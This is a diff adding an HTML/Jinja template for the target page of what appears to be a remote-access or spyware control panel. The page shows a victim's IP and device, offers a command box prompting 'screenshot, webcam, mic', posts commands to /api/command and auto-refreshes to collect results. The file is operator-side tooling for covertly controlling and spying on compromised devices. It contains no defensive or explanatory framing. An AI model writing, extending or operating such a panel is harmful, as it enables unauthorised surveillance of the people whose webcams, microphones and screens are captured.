@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html>
+<head><title>🎯 {{ target_id }}</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:Arial;background:#0a0a0a;color:#00ff00;padding:20px}
+.container{max-width:800px;margin:0 auto}
+.header{display:flex;justify-content:space-between;border-bottom:1px solid #00ff00;padding-bottom:10px}
+a{color:#00ff00;text-decoration:none}
+.card{background:#1a1a1a;padding:15px;border-radius:10px;border:1px solid #333;margin:10px 0}
+.cmd-box{display:flex;gap:10px;margin:10px 0}
+.cmd-box input{flex:1;padding:10px;background:#0a0a0a;color:#00ff00;border:1px solid #333;border-radius:6px}
+.cmd-box button{padding:10px 20px;background:#00ff00;color:#0a0a0a;border:none;border-radius:6px;cursor:pointer}
+.cmd-box button:hover{background:#ffcc00}
+.item{padding:6px 0;border-bottom:1px solid #222;color:#888}
+.item .hl{color:#00ff00}
+.empty{color:#444;text-align:center;padding:15px}
+</style>
+</head>
+<body>
+<div class="container">
+<div class="header"><h1>🎯 {{ target_id }}</h1><a href="/targets">← Back</a></div>
+<div class="card"><p>📡 IP: {{ info.get('ip','Unknown') }}</p><p>📱 Device: {{ info.get('device','Unknown') }}</p></div>
+<div class="card"><h3>⚡ Send Command</h3><div class="cmd-box"><input id="cmd" placeholder="screenshot, webcam, mic..."><button onclick="send()">Send</button></div></div>
+<div class="card"><h3>📊 Results</h3>{% if results %}{% for r in results|reverse %}<div class="item"><span class="hl">{{ r.command }}</span> - {{ r.time }}</div>{% endfor %}{% else %}<div class="empty">No results</div>{% endif %}</div>
+</div>
+<script>
+function send(){const c=document.getElementById('cmd').value;if(!c)return;fetch('/api/command',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({target_id:'{{ target_id }}',command:c})}).then(()=>{document.getElementById('cmd').value='';location.reload()})}
+document.getElementById('cmd').addEventListener('keypress',function(e){if(e.key==='Enter')send()});
+setInterval(()=>location.reload(),8000);
+</script>
+</body>
+</html>
